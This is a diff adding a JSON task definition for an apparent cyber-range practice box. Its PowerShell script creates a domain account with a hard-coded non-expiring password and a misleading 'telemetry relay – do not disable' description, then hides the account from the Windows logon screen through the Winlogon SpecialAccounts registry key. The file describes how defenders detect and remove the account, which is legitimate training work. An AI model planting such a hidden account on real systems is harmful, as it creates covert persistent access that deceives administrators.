@@ -1,0 +1,10 @@
+{
+  "name": "ad-hidden-user-win",
+  "description": "Practice-box helper (Active Directory + Windows): creates domain account $USERNAME and hides it from the interactive logon name list (Winlogon SpecialAccounts\\UserList = 0) and from the Users folder view. The account still authenticates, still shows in AD queries, and is what a careful hunter finds by diffing enabled accounts against group membership. Vars: USERNAME (default svc_redcell); PASSWORD (default RedCell!2026). Hardened state: the hidden account is gone or disabled and the SpecialAccounts entry is cleared. Pairs with a powershell_json check. Idempotent.",
+  "platform": "windows",
+  "category": "misconfiguration",
+  "type": "powershell",
+  "run_as": "Administrator",
+  "script": "$u = if ($USERNAME) { $USERNAME } else { 'svc_redcell' }\n$p = if ($PASSWORD) { $PASSWORD } else { 'RedCell!2026' }\nImport-Module ActiveDirectory -ErrorAction Ignore\n$existing = Get-ADUser -Filter \"SamAccountName -eq '$u'\" -ErrorAction Ignore\nif (-not $existing) {\n    New-ADUser -Name $u -SamAccountName $u -DisplayName 'Ops telemetry relay' -Description 'telemetry relay - do not disable' -AccountPassword (ConvertTo-SecureString $p -AsPlainText -Force) -Enabled $true -PasswordNeverExpires $true\n} else {\n    Set-ADUser -Identity $u -Description 'telemetry relay - do not disable' -Enabled $true\n}\n$key = 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList'\nif (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }\nSet-ItemProperty -Path $key -Name $u -Value 0 -Type DWord\nWrite-Output \"hidden account planted: $u\"\n$Error.Clear()\n",
+  "depends_on": []
+}
